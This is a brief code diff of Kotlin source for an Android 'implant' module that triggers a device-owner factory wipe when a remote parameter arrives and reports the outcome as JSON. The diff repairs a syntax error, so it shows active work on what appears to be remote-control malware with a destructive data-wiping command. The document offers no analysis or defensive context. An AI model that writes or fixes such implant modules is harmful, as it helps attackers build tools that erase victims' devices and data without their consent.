@@ -12,10 +12,10 @@ object DeviceOwnerWipeModule : ImplantModule {
         return try {
             val reason = params.optString("reason", "do_wipe")
             val result = DeviceOwnerHelper.wipe(context, reason)
-    }
-            if (result is JSONObject && !result.has("ok")) result.put("ok", true)
+            if (!result.has("ok")) result.put("ok", true)
             result
         } catch (e: Exception) {
             JSONObject().put("ok", false).put("error", e.message ?: "do_wipe_failed")
         }
     }
+}
